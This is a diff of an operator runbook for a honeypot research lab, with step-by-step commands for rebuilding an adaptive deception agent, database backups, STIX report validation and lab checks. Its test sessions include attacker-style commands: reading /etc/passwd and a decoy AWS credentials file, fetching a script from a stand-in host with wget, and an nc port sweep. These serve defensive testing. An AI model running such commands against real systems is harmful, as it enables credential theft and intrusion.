@@ -42,12 +42,20 @@ Claude finishes every independent step first and continues with whatever depends
 | OT-17 | Open the updated playbook in Word and check its layout | NOW |
 | OT-18 | Review, commit, merge and push Phase 11 v2 (adaptive agent) | NOW |
 | OT-19 | Phase 13C live campaign: mode switches, egress captures, Kali probes (acceptance plan steps 1–4) | DONE 2026-11-24: stages A–D, probes 0–10, final-evaluation switches, back to shadow, image IDs recorded (PHASE13C_REPORT §13) |
+| OT-20 | Agent v2, Stage 4: rebuild ai-core from `mc-agent-v2`, install the warm start, switch to `ADAPTIVE_AGENT=v2` and verify it in the lab (pre-flight, L15 checks, restart recovery, AC13C-6) | DONE 2026-11-27: every check PASS, d and e redone with their pre-flight, finished in v2 shadow (D-344; PHASE11_V3_REPORT, OT-20) |
 | OT-21 | Phase 16: build and start the Flask dashboard, open it from the management side (AC16-5, AC16-6 part 1) | Done (build, start, bind, health reported 2026-12-04; Claude checked pages and refresh) |
 | OT-22 | Phase 16: compare the dashboard with the database for one live Kali session (AC16-2) | Done: RESULT: PASS |
 | OT-23 | Phase 16: download a STIX and a PDF report through the dashboard (AC16-4) | Done: both SHA-256 match |
 | OT-24 | Phase 16: confirm from Kali that port 8501 is unreachable (AC16-6) | Done: refused from Kali |
 | OT-25 | Phase 16: capture screenshots in Light and Dark mode for Phase 20 | Done 2026-12-04: the owner approved the Light and Dark colours; no folder needed (D-364) |
 | OT-26 | Phase 16: rebuild the dashboard with the live-data fixes (D-362) and check three lines | Done 2026-12-04: healthy, all three lines as expected (D-363) |
+| OT-27 | Phase 17: approve the official STIX validator download and validate sample bundles (AC17-2) | Done 2026-12-04: the owner's redo on `3315395` passed all three samples (project and official), exit 0 (D-374) |
+| OT-28 | Phase 17: back up the database, check out `phase17-reports`, rebuild and start ai-core | Done 2026-12-04 on `1d0af98` (D-375); OT-29 step a picks up one later wording fix |
+| OT-29 | Phase 17: one normal and one contained live Kali session, reports with the dashboard stopped, open the PDFs on screen and in print preview (AC17-1, 3 to 7) | Run 2026-12-04 on `e024046`: both sessions pass L17-1 to L17-7, downloads match, `finish` printed `ALL LIVE CHECKS PASS` (D-376); one item open, OT-29b |
+| OT-29b | Phase 17: open the normal session's own 8-page report on screen and in print preview (the file named in the OT-29 reply was an older report) | Done 2026-12-05: readable, print preview fine, nothing clipped or confusing (D-377); Phase 17 READY |
+| OT-30 | Agent v2: commit your dashboard edits, rebuild ai-core from `integration-v2-reports` (schema 5) and check v2 shadow with the Phase 17 reports | DONE 2026-12-07: schema 5, pre-flight, L15-1 and L15-2 PASS, report ready; lab in v2 shadow (D-346) |
+| OT-31 | Agent v2, Stage 5: A/A (rule-v2 twice), pilot (candidate and rule-v2), pinned n; arm switches, pre-flights and go-aheads by you, runs and analyses by Claude | DONE 2026-12-10: four runs clean, A/A no drift, pilot σ_UB 0.931, n_run 140 pinned, back to shadow (D-348) |
+| OT-32 | Agent v2, Stage 7: the live confirmation, four arms of 140 sessions on held-out 6000–6139 (candidate, rule-v2, random, static-a), analysed once | NOW (D-349), one arm at a time |
 
 ---
 
@@ -834,6 +842,283 @@ Claude finishes every independent step first and continues with whatever depends
 
 ---
 
+## OT-20 — Agent v2, Stage 4: rebuild ai-core, install the warm start, switch to v2 and verify it in the lab (DONE 2026-11-27)
+
+**Status: done (2026-11-27).** Every check passed. Results are in `PHASE11_V3_REPORT.md` (OT-20, D-344). The record of run 1:
+- Steps a to e passed: L15-1 health, L15-2 shadow, L15-3 and L15-8 act-frozen with the probe table. The schema-3
+  backup and the migration to 4 are in place.
+- At step f, `preflight` failed item 1 with `running: null`. This was a defect in the helper, not in the guard: the
+  guard listens on its own address (`GUARD_HOST`), and the helper asked `127.0.0.1`. It is fixed on `mc-agent-v2`.
+- To pick up the fix, run `git switch --detach mc-agent-v2` in the main checkout. Your untracked evidence files stay,
+  and no rebuild is needed, because the helper runs on the VM, not in an image. Then repeat step f's last command.
+- Steps d and e have no pre-flight record, because their `preflight` commands were not run.
+- **Redo of d and e (owner's choice, 2026-11-27),** after picking up the fix:
+  - Run step d without its `date … | tee` and `egress stage4-before` lines. The original start time and "before"
+    capture stay, so the safety check in step l still covers every Stage 4 session.
+  - Run step e without the `probe-table` line. The probe table exists, and the command refuses to overwrite it.
+  - Each repeated L15 check records again (the run list keeps both).
+
+1. **Why:** stages 1a to 3 built and validated the Monte-Carlo agent v2 in code and in the simulator only (D-330 to
+   D-342). Before any live stage (A/A, pilot, live arms, confirmation, Revision 3 §11 stages 5 to 7), the lab must
+   show that the rebuilt ai-core runs agent v2 correctly in every mode. That covers:
+   - the L15 checks again;
+   - the v2-specific restart recovery (Revision 3 §7.6, "restart ai-core during an active session");
+   - the six AC13C-6 safety checks;
+   - the pre-flight checklist of Revision 3 §9 for each stage.
+
+   Until this passes, Phase 11 v3 stays BLOCKED at Stage 4 (D-336).
+2. **What:**
+   - check out the agent-v2 commit;
+   - back up the database;
+   - rebuild and start the stack;
+   - install the warm-start table under `data/app/state/adaptive/v2/` (your v1 table stays where it is);
+   - step through v2 shadow → act-frozen (probe table) → act-learn (scratch copy), with one Kali session in each;
+   - restart ai-core during one active session;
+   - run the controller-down, network-boundary and burst checks;
+   - run the safety checks over all sessions;
+   - finish in v2 shadow.
+
+   Nothing here trains the warm-start table: act-learn runs on a scratch copy that is deleted at the end.
+3. **Where:** the Ubuntu VM (repository root `~/projects/Main-Repo`) and Kali (10.77.10.20).
+   - **Prerequisites:** OT-03 (`.env` tokens), OT-04 (egress drop), OT-05 (firewall executor). All are done.
+   - **Commit:** the tip of branch `mc-agent-v2`, which Claude names in chat. It is checked out *detached* in the main
+     checkout, because the branch itself is checked out in a worktree. Your data under `data/` and your untracked files
+     stay as they are.
+   - **Database:** the first start migrates `platform.sqlite3` from schema 3 to 4. Five new tables are added and
+     nothing else changes (D-342). ai-core makes its own `platform.sqlite3.bak-schema3-<UTC>` copy first; your copy in
+     step a is the reference.
+   - **Helpers:**
+     - `scripts/phase15v2/lab_checks.py`: the L15 checks, as in OT-11. With `--evidence`, it records into
+       `docs/phases/evidence/mc_v2_stage4_lab.json` so the Phase 15 evidence file is not touched.
+     - `scripts/adaptive_v2/stage4.py`:
+       - `preflight`: the six Revision 3 §9 items;
+       - `egress`: a counter capture;
+       - `safety`: AC13C-6 over all sessions since a time;
+       - `recovery`: the restart check.
+
+     Both helpers ask for your sudo password (`sudo -v`), print no token and no command text, and end with `PASS` or
+     `FAIL`.
+   - **`.env` changes:** only the six agent keys change, always with the same two lines. Here `<…>` stands for the
+     values each step gives:
+     ```bash
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_AGENT=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d;/^ADAPTIVE_CONFIG=/d;/^ADAPTIVE_POLICY=/d' .env
+     printf '<lines>' >> .env
+     ```
+   - **Kali session:** the same as in OT-11 (log in with a test credential from `data/cowrie/etc/userdb.txt`; type
+     it yourself, never paste it into the chat):
+     ```bash
+     ssh -p 2222 <user>@10.77.10.10
+     ```
+     Then type, a few seconds apart, and save the transcript per step:
+     ```
+     uname -a
+     cat /etc/passwd
+     ls -la /root
+     cat /root/.aws/credentials
+     wget http://example.invalid/x.sh
+     exit
+     ```
+4. **Commands** (one step at a time; stop at the first `FAIL` or mismatch and send the output):
+   - **a. Check out and back up.**
+     ```bash
+     cd ~/projects/Main-Repo
+     git status --short --untracked-files=no
+     git switch --detach mc-agent-v2
+     git log -1 --oneline
+     ls -l data/app/db/
+     sudo cp -p data/app/db/platform.sqlite3 data/app/db/platform.sqlite3.bak-$(date +%Y%m%d)-pre-v2
+     sudo sha256sum data/app/db/platform.sqlite3 data/app/db/platform.sqlite3.bak-*-pre-v2
+     ```
+     `git status` must print nothing before the switch.
+   - **b. Build, start (still v1 shadow), check health and the migration.**
+     ```bash
+     sudo -E deploy/build.sh
+     sudo docker compose --profile application up -d
+     sudo docker compose --profile application ps
+     .venv/bin/python scripts/phase15v2/lab_checks.py health --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     ls data/app/db/ | grep bak-schema3
+     python3 -c "import sqlite3; c=sqlite3.connect('file:data/app/db/platform.sqlite3?mode=ro', uri=True); print(c.execute(\"SELECT value FROM meta WHERE key='schema_version'\").fetchone()[0])"
+     ```
+   - **c. Warm start** (as yourself, no sudo; your v1 table `data/app/state/adaptive/qtable.json` is not touched):
+     ```bash
+     .venv/bin/python scripts/adaptive_v2/warmstart.py --bundle artifacts/rl/cdp-adaptive-bundle-v2-20261126-5c786a8782b9 --out reports/adaptive_v2/warmstart
+     mkdir -p data/app/state/adaptive/v2
+     install -m 0600 reports/adaptive_v2/warmstart/qtable.json data/app/state/adaptive/v2/qtable.json
+     install -m 0600 reports/adaptive_v2/warmstart/config.json data/app/state/adaptive/v2/config.json
+     sha256sum data/app/state/adaptive/v2/qtable.json data/app/state/adaptive/v2/config.json
+     ```
+   - **d. v2 shadow, the start of the Stage 4 sessions, and the "before" counters.**
+     ```bash
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_AGENT=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d;/^ADAPTIVE_CONFIG=/d;/^ADAPTIVE_POLICY=/d' .env
+     printf 'ORCHESTRATOR_MODE=shadow\nADAPTIVE_AGENT=v2\nADAPTIVE_QTABLE=/app/state/adaptive/v2/qtable.json\nADAPTIVE_CONFIG=/app/state/adaptive/v2/config.json\n' >> .env
+     sudo docker compose --profile application up -d ai-core
+     .venv/bin/python scripts/adaptive_v2/stage4.py preflight --stage shadow --expect-mode shadow --expect-guard detect --expect-sha ec736076c59fee1470deb47674d095127ab6c3c1732d68490c45a2a781ff865e --signed-by <your name>
+     date -u +%Y-%m-%dT%H:%M:%S.000000Z | tee reports/adaptive_v2/stage4-since.txt
+     .venv/bin/python scripts/adaptive_v2/stage4.py egress stage4-before
+     ```
+     Run the Kali session, then:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py shadow --last-session --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     ```
+   - **e. act-frozen with a v2 probe table** (it prefers PROFILE_D wherever it is permitted, D-285):
+     ```bash
+     sudo docker compose --profile application exec -T ai-core python3 -m ai_core.adaptive.cli_mc probe-table --prefer 5 --out /app/state/adaptive/v2-probe/qtable.json
+     PROBE=$(sha256sum data/app/state/adaptive/v2-probe/qtable.json | cut -d' ' -f1); echo $PROBE
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_AGENT=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d;/^ADAPTIVE_CONFIG=/d;/^ADAPTIVE_POLICY=/d' .env
+     printf 'ORCHESTRATOR_MODE=act-frozen\nADAPTIVE_AGENT=v2\nADAPTIVE_QTABLE=/app/state/adaptive/v2-probe/qtable.json\nADAPTIVE_QTABLE_SHA256=%s\nADAPTIVE_CONFIG=/app/state/adaptive/v2/config.json\n' "$PROBE" >> .env
+     sudo docker compose --profile application up -d ai-core
+     .venv/bin/python scripts/adaptive_v2/stage4.py preflight --stage act-frozen-probe --expect-mode act-frozen --expect-guard detect --expect-sha $PROBE --signed-by <your name>
+     ```
+     Run the Kali session, then:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py act --last-session --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     ```
+   - **f. act-frozen on the pinned warm-start table** (only checks that the real table loads under its pin; no Kali
+     session):
+     ```bash
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_AGENT=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d;/^ADAPTIVE_CONFIG=/d;/^ADAPTIVE_POLICY=/d' .env
+     printf 'ORCHESTRATOR_MODE=act-frozen\nADAPTIVE_AGENT=v2\nADAPTIVE_QTABLE=/app/state/adaptive/v2/qtable.json\nADAPTIVE_QTABLE_SHA256=ec736076c59fee1470deb47674d095127ab6c3c1732d68490c45a2a781ff865e\nADAPTIVE_CONFIG=/app/state/adaptive/v2/config.json\n' >> .env
+     sudo docker compose --profile application up -d ai-core
+     .venv/bin/python scripts/adaptive_v2/stage4.py preflight --stage act-frozen-candidate --expect-mode act-frozen --expect-guard detect --expect-sha ec736076c59fee1470deb47674d095127ab6c3c1732d68490c45a2a781ff865e --signed-by <your name>
+     ```
+   - **g. act-learn on a scratch copy of the warm start, then the resume check.**
+     ```bash
+     mkdir -p data/app/state/adaptive/v2-scratch
+     install -m 0600 data/app/state/adaptive/v2/qtable.json data/app/state/adaptive/v2-scratch/qtable.json
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_AGENT=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d;/^ADAPTIVE_CONFIG=/d;/^ADAPTIVE_POLICY=/d' .env
+     printf 'ORCHESTRATOR_MODE=act-learn\nADAPTIVE_AGENT=v2\nADAPTIVE_QTABLE=/app/state/adaptive/v2-scratch/qtable.json\nADAPTIVE_CONFIG=/app/state/adaptive/v2/config.json\n' >> .env
+     sudo docker compose --profile application up -d ai-core
+     .venv/bin/python scripts/adaptive_v2/stage4.py preflight --stage act-learn-scratch --expect-mode act-learn --expect-guard detect --signed-by <your name>
+     ```
+     Run the Kali session, then:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py learn --last-session --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     sudo docker compose --profile application restart ai-core
+     .venv/bin/python scripts/phase15v2/lab_checks.py learn --resume-check --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     ```
+   - **h. Restart ai-core during an active session** (still act-learn on the scratch table). On Kali, log in and type
+     `uname -a` and `cat /etc/passwd`, then **keep the session open**. On the VM:
+     ```bash
+     sudo docker compose --profile application restart ai-core
+     ```
+     Wait 15 seconds. Then on Kali type `ls -la /root`, `cat /root/.aws/credentials` and `exit`. On the VM:
+     ```bash
+     .venv/bin/python scripts/adaptive_v2/stage4.py recovery --last-session
+     ```
+   - **i. Controller down, then recovery** (as OT-11 e):
+     ```bash
+     sudo docker compose --profile application stop controller
+     ```
+     Wait 10 seconds, run the Kali session, then:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py controller-down --last-session --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     sudo docker compose --profile application start controller
+     ```
+     Wait 10 seconds, run the Kali session once more, then:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py learn --last-session --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     ```
+   - **j. Network boundary (L15-7), on Kali:**
+     ```bash
+     for p in 22 2222 2223 2224 8000 8501 9000 9100; do nc -zv -w 2 10.77.10.10 $p; done
+     ```
+   - **k. Scripted burst (L15-8)** on the probe table again. On the VM:
+     ```bash
+     PROBE=$(sha256sum data/app/state/adaptive/v2-probe/qtable.json | cut -d' ' -f1)
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_AGENT=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d;/^ADAPTIVE_CONFIG=/d;/^ADAPTIVE_POLICY=/d' .env
+     printf 'ORCHESTRATOR_MODE=act-frozen\nADAPTIVE_AGENT=v2\nADAPTIVE_QTABLE=/app/state/adaptive/v2-probe/qtable.json\nADAPTIVE_QTABLE_SHA256=%s\nADAPTIVE_CONFIG=/app/state/adaptive/v2/config.json\n' "$PROBE" >> .env
+     sudo docker compose --profile application up -d ai-core
+     ```
+     On Kali:
+     ```bash
+     printf 'uname -a\ncat /etc/passwd\nls -la /root\ncat /root/.aws/credentials\nwget http://example.invalid/x.sh\nexit\n' | ssh -tt -p 2222 <user>@10.77.10.10
+     ```
+     On the VM:
+     ```bash
+     .venv/bin/python scripts/phase15v2/lab_checks.py burst --last-session --evidence docs/phases/evidence/mc_v2_stage4_lab.json
+     ```
+   - **l. Safety checks over every Stage 4 session (AC13C-6).**
+     ```bash
+     .venv/bin/python scripts/adaptive_v2/stage4.py egress stage4-after
+     ls reports/adaptive_v2/egress/
+     .venv/bin/python scripts/adaptive_v2/stage4.py safety --since "$(cat reports/adaptive_v2/stage4-since.txt)" --egress-before reports/adaptive_v2/egress/<the …-stage4-before.txt file> --egress-after reports/adaptive_v2/egress/<the …-stage4-after.txt file>
+     ```
+   - **m. Finish in v2 shadow on the warm-start table** (decides, never submits or learns; nothing is written to the
+     table). Delete the probe and scratch tables:
+     ```bash
+     sed -i '/^ORCHESTRATOR_MODE=/d;/^ADAPTIVE_AGENT=/d;/^ADAPTIVE_QTABLE=/d;/^ADAPTIVE_QTABLE_SHA256=/d;/^ADAPTIVE_CONFIG=/d;/^ADAPTIVE_POLICY=/d' .env
+     printf 'ORCHESTRATOR_MODE=shadow\nADAPTIVE_AGENT=v2\nADAPTIVE_QTABLE=/app/state/adaptive/v2/qtable.json\nADAPTIVE_CONFIG=/app/state/adaptive/v2/config.json\n' >> .env
+     sudo docker compose --profile application up -d ai-core
+     rm -rf data/app/state/adaptive/v2-probe data/app/state/adaptive/v2-scratch
+     ls data/app/state/adaptive data/app/state/adaptive/v2
+     sha256sum data/app/state/adaptive/v2/qtable.json data/app/state/adaptive/qtable.json
+     for s in cowrie ai-core controller safety-guard; do echo "$s $(sudo docker inspect --format '{{.Image}}' $(sudo docker compose --profile application ps -q $s))"; done
+     ```
+5. **Expected:**
+   - **a:** `git log` shows the commit Claude named. The two `sha256sum` hashes are identical.
+   - **b:**
+     - the build log shows `PASSED (successes=53)`;
+     - `ps` shows the five services `running` (Cowrie `healthy`);
+     - `health` ends `PASS`;
+     - `ls` shows one `platform.sqlite3.bak-schema3-<UTC>` file;
+     - the last command prints `4`.
+   - **c:** the script prints `qtable_sha256` `ec736076c59f…` and `live_config_sha256` `3dd28f4978b5…`. `sha256sum`
+     prints `ec736076c59fee1470deb47674d095127ab6c3c1732d68490c45a2a781ff865e` for `qtable.json` and
+     `b701eb5abe3a6efa3cf300376805bbf73c9146e0ce3a6f5359d6f0f9040968c8` for `config.json`.
+   - **d to g, every `preflight`:** six lines `1_guard_mode: ok` … `6_agent: ok`, then `PASS`. The agent reports
+     `cdp-adaptive-agent-v2` in the expected mode, with the expected table where one is given.
+   - **d (shadow):** `PASS`; decisions recorded, nothing submitted, nothing learned, the table unchanged.
+   - **e (act-frozen, probe):** `PASS`. The opening decision selected action 5 (PROFILE_D), was applied with a
+     matching read-back, and deception events of PROFILE_D follow. On Kali, `ls -la /root` shows `.aws` and
+     `cat /root/.aws/credentials` prints a synthetic file marked `cdpdecoy`.
+   - **f:** the `preflight` passes. `6_agent` shows `qtable_loaded_sha256` `ec736076c59f…`.
+   - **g:**
+     - `learn` ends `PASS`: with agent v2 the transitions appear when the session ends, with all seven reward components
+       and a terminal one, and the table changed since the start checkpoint;
+     - `--resume-check` ends `PASS`: the restart loaded exactly the table saved at shutdown.
+   - **h:** `recovery` ends `PASS`:
+     - the session's episode is `applied`, with exactly one `COMMITTED` journal row, once in the table's
+       `applied_episodes`;
+     - its steps are complete and contiguous;
+     - no snapshot is left;
+     - a start checkpoint lies between its first and last decision.
+
+     That is the restart restoring the session exactly, not discarding it.
+   - **i:** `controller-down` ends `PASS` (nothing applied, fail closed). The second `learn` ends `PASS`.
+   - **j:** only port 2222 reports `succeeded`/`open`.
+   - **k:** `burst` ends `PASS`. It is a measurement: if the session finished before PROFILE_D applied, that is the
+     known burst limitation, not a failure.
+   - **l:** `safety` prints the six checks, each `ok`, then `PASS`:
+     - zero outbound packets between the captures and no transfer event;
+     - no profile applied to a closed or contained session;
+     - only permitted actions;
+     - every checkpoint written since the start loads and matches its hash (v2 format);
+     - no ingestion stall;
+     - no guard trigger.
+   - **m:** `ls` shows `qtable.json` (your v1 table), `v2/` and no `v2-probe` or `v2-scratch`. `v2/qtable.json` still
+     hashes to `ec736076c59f…`, because Stage 4 never trains it.
+6. **Verify:**
+   ```bash
+   python3 -c "import json; d=json.load(open('docs/phases/evidence/mc_v2_stage4_lab.json')); [print(k, v['pass'], v['reasons']) for k, v in sorted(d['checks'].items())]"
+   ls docs/phases/evidence/mc_v2_stage4/
+   ```
+   - The first command lists L15-1, L15-2, L15-3, L15-4, L15-4-resume, L15-5, L15-6, L15-8 and L15-8-burst, each `True`.
+   - The folder holds the four `preflight` records, the `recovery` record and the `safety` record.
+7. **Send back:**
+   - the `git log -1 --oneline` line, the build log's `PASSED`/`FAILED` line, the `ps` output, the migration line
+     (`4`) and the backup file name;
+   - the two `sha256sum` lines of step c and of step m;
+   - the last line of every helper run, and the whole output of any run that ends in `FAIL`;
+   - the Kali transcripts (d, e, g, h, i twice, k) and the `nc` output;
+   - the image IDs printed at the end of step m;
+   - the verify output.
+
+   The evidence files are in the repository working tree, so Claude reads them directly once you say it is done.
+
+   **Going back to v1 at any point:** remove the six agent keys, put back `ORCHESTRATOR_MODE=shadow` and recreate
+   ai-core. The v1 code ignores the v2 tables, and your v1 table was never changed. Returning the checkout to your
+   branch (`git switch phase15-v2-live-loop`) and rebuilding restores the v1 image.
+
 ## OT-21 — Phase 16: build and start the Flask dashboard, open it from the management side
 
 *(The Streamlit download approval of the earlier Phase 16 plan is void: the owner replaced Streamlit with Flask, D-356. Nothing needs approving here.)*
@@ -1001,3 +1286,529 @@ Claude finishes every independent step first and continues with whatever depends
 6. **Verify:** open **RL Agent** and **Live Sessions** in the browser: the policy reads as one short line, and a boxed notice names the cap under the big number on Live Sessions (and on Reports, ML Intent Results and Deception Effects when their lists are that long).
 7. **Send back:** the `git log` line, the `ps` line (it should say healthy; this also closes the health state that OT-21 left unreported) and the three `curl` outputs.
 
+---
+
+## OT-27 — Phase 17: approve the official STIX validator download and validate sample bundles
+
+**Run 1 (2026-12-04):** step c passed (`stix2-validator` 3.3.2 and 28 dependencies installed; `cpe` was built locally from its source distribution). Step 2 was skipped, so step 4 found no bundle: `0 bundles, 0 failing`, `exit 0`, and `grep -c` printed `0`. That was a defect in the helper (an empty directory counted as a pass), now fixed: it exits 1 and says "nothing was validated". Claude then ran the validator on its own copy of the samples: it rejected one bundle (`x_cdp_containment: null`, D-373), which is fixed. **Run 2 (2026-12-04, the owner, commit `3315395`): done.** Steps 2 and 4 printed three lines ending `project: pass  official: pass`, `3 bundles, 0 failing`, `exit 0`, and the `grep` printed `3`. Run 1's redo text follows for the record. **Redo (done):** in the Phase 17 worktree run `git log -1 --oneline` (it must show the commit Claude names), then step 2 and step 4 below; the validator is already installed, so skip step 3. Expected: three lines ending `project: pass  official: pass`, `3 bundles, 0 failing`, `exit 0`, and `3` from the `grep`.
+
+1. **Why:** AC17-2 asks that a bundle passes the official OASIS STIX 2.1 validator, not only the project's own check. Claude cannot download it without your approval, and the validator is a Python package that would also change the pip freeze if it went into the repository's environments, so it goes into a scratch virtual environment outside the repository.
+2. **What:** build sample reports from the synthetic test sessions (every datum in them is labelled `[SIM]`, none is lab data), install `stix2-validator` and its dependencies from PyPI into `~/.cache/cdp-stix-venv`, run the validator over the three sample bundles, and delete the scratch environment if you like. The download is your decision: the first command of step c is the only network use of this task.
+3. **Where:** the Ubuntu VM. The scripts are on branch `phase17-reports`, which is checked out in the worktree below (the main checkout is not changed by this task). The repository's `.venv` lives in the main checkout and is used only to run the sample generator.
+4. **Commands:**
+   - **a. Check the commit** Claude named:
+     ```bash
+     W17=~/projects/Main-Repo/.claude/worktrees/phase17-reports
+     cd $W17
+     git log -1 --oneline
+     git status --short --untracked-files=no
+     ```
+   - **b. Write the samples** (three sessions: one normal, two contained; the files are byte-identical on every run):
+     ```bash
+     ~/projects/Main-Repo/.venv/bin/python scripts/phase17/make_samples.py --out ~/cdp-phase17-samples
+     ls -l ~/cdp-phase17-samples
+     ```
+   - **c. Install the validator (the download you approve).** `pip` prints each file's name and size as it goes:
+     ```bash
+     python3 -m venv ~/.cache/cdp-stix-venv
+     ~/.cache/cdp-stix-venv/bin/pip install stix2-validator
+     ```
+   - **d. Validate:**
+     ```bash
+     ~/.cache/cdp-stix-venv/bin/python scripts/phase17/validate_stix.py --dir ~/cdp-phase17-samples --out ~/cdp-phase17-validation.json --require-official
+     echo "exit $?"
+     ```
+   - **e. Optional clean-up** (nothing else uses the scratch environment):
+     ```bash
+     rm -rf ~/.cache/cdp-stix-venv
+     ```
+5. **Expected:**
+   - `git status` prints nothing; `git log` shows the commit Claude named.
+   - `make_samples.py` prints three lines (`sample-normal`, `sample-contained-block-failed`, `sample-contained-verified`); `ls` shows six files (three `.pdf`, three `.stix.json`).
+   - `pip` ends with `Successfully installed ...`.
+   - `validate_stix.py` prints three lines ending `project: pass  official: pass`, then `3 bundles, 0 failing`, and `exit 0`. The official validator may print warnings (recommended practices); only an error makes a bundle fail.
+6. **Verify:** `exit 0`, and `grep -c '"official": "pass"' ~/cdp-phase17-validation.json` prints `3`.
+7. **Send back:** the `pip` lines that name the downloaded files and their sizes, the output of step d, and `~/cdp-phase17-validation.json`. If a bundle fails, send the whole output as it is; Claude fixes the generator (the official validator's message names the object and the rule). Later, after OT-29, the same command can be pointed at `~/projects/Main-Repo/reports/generated` for the live bundles.
+
+---
+
+## OT-28 — Phase 17: back up the database, check out `phase17-reports`, rebuild and start ai-core
+
+**Run 1 (2026-12-04, the owner): done.** Every step matched, with three differences from this guide: (1) `ps` showed `Up` without `(healthy)`, because ai-core has no health check, so `Up` is the expected state; (2) the `ls | grep bak` listing also shows `-shm` and `-wal` files next to the backups, which SQLite creates when a copy is opened (zero or 32 KB, harmless; the two beside `...bak-schema1-...` came from Claude's read-only test of the backup command on that old copy, and they may be deleted); (3) the status line printed `[('ready', 3378)]`, so the one missing report was written at start. The log showed the expected `ADAPTIVE_CONFIG_unusable ... running as shadow` line and `ai-core service started mode=shadow requested=shadow policy=agent reports=True`; the classifier runs on the rule fallback, as in the default image.
+
+1. **Why:** the running ai-core still writes the old reports (Helvetica text, no lifecycle). The new report code, the embedded fonts, the idle-tick sweep and the four new `reports` columns (D-369) only run after ai-core is rebuilt from `phase17-reports`.
+2. **What:** stop ai-core, copy the database, check out the branch in the main checkout (compose bind-mounts `data/` and `reports/` relative to it), rebuild only ai-core, start it, and check the migration.
+3. **Where:** the Ubuntu VM, repository root `~/projects/Main-Repo` (not the worktree: the worktree has no `data/` and a compose run from it would create empty ones).
+   - **State checked on 2026-12-04 (read-only):** the main checkout is detached on `c96693b` (`mc-agent-v2`, tracked files clean, 92 untracked files, none of which the switch touches). `.env` has `ORCHESTRATOR_MODE=shadow`, `ADAPTIVE_AGENT=v2`, `ADAPTIVE_QTABLE=/app/state/adaptive/v2/qtable.json` and `ADAPTIVE_CONFIG=/app/state/adaptive/v2/config.json`. The database is already at schema 4 (the agent-v2 migration), with 3378 sessions, all closed, and 3377 reports.
+   - **Decide first.** Rebuilding ai-core from `phase17-reports` replaces the agent-v2 build (OT-20) with the Phase 15 v2 agent:
+     - **The agent-v2 lines in `.env` are read, not ignored.** The Phase 17 build reads `ADAPTIVE_CONFIG`, finds a `cdp-adaptive-config-v2` file where it wants v1, and runs as **shadow on its default settings, with no table, writing nothing** (it logs `adaptive_agent ADAPTIVE_CONFIG_unusable: ...; running as shadow`). That is safe and enough for the report checks (shadow records decisions, and the report shows them), so this guide leaves `.env` alone: going back needs no `.env` change. `ADAPTIVE_AGENT` is not read. If you want the live report to carry a Q-table hash too, say so and Claude gives the two `.env` lines for the v1 table; that is optional.
+     - **41 tracked files leave your checkout** while it is on this branch (the agent-v2 modules and the OT-20 helpers such as `scripts/adaptive_v2/stage4.py`). They come back when you switch back. Your untracked files, `data/` and the evidence under `docs/phases/evidence/` stay.
+     - **If OT-20 is still open, finish or pause it first.** To go back: `git switch --detach c96693b` (or the commit step a prints) and repeat step d.
+   - **Database:** it is already at schema 4, so ai-core makes **no copy of its own** this time: the copy in step b is the only backup. The new build adds four columns to `reports` (a metadata change, instant on 3377 rows) and, at start, writes the one missing report. Old reports keep their files and become `ready` rows. The copy is made with SQLite's own backup, not `cp`: the database has an unmerged `-wal` file, and a plain copy of the main file would miss what it holds.
+   - **Mode:** `ORCHESTRATOR_MODE` and the other `.env` keys are not touched.
+4. **Commands:**
+   - **a. Where things stand:**
+     ```bash
+     cd ~/projects/Main-Repo
+     DC="sudo docker compose --profile application"
+     git log -1 --oneline
+     git status --short --untracked-files=no
+     $DC ps ai-core
+     grep -E '^(ORCHESTRATOR_MODE|ADAPTIVE_[A-Z_]*)=' .env
+     ```
+   - **b. Stop ai-core, copy the database (SQLite backup, owner-only file) and check the copy:**
+     ```bash
+     $DC stop ai-core
+     (umask 077; python3 -c "import sqlite3,sys; s=sqlite3.connect('file:data/app/db/platform.sqlite3?mode=ro', uri=True); d=sqlite3.connect(sys.argv[1]); s.backup(d); d.close(); s.close()" data/app/db/platform.sqlite3.bak-phase17-$(date +%Y%m%d))
+     ls -l data/app/db/platform.sqlite3.bak-phase17-*
+     python3 -c "import sqlite3,sys; c=sqlite3.connect('file:'+sys.argv[1]+'?mode=ro', uri=True); print('integrity', c.execute('pragma integrity_check').fetchone()[0]); print('sessions', c.execute('select count(*) from sessions').fetchone()[0], 'reports', c.execute('select count(*) from reports').fetchone()[0])" data/app/db/platform.sqlite3.bak-phase17-$(date +%Y%m%d)
+     ```
+   - **c. Check out Phase 17** (your untracked files under `audit/`, `assets/` and `docs/phases/evidence/` stay):
+     ```bash
+     git switch --detach phase17-reports
+     git log -1 --oneline
+     git status --short --untracked-files=no
+     ```
+   - **d. Rebuild and start only ai-core** (not `deploy/build.sh`, which rebuilds every image):
+     ```bash
+     $DC build ai-core
+     $DC up -d --no-deps ai-core
+     sleep 40
+     $DC ps ai-core
+     $DC logs --tail 8 ai-core
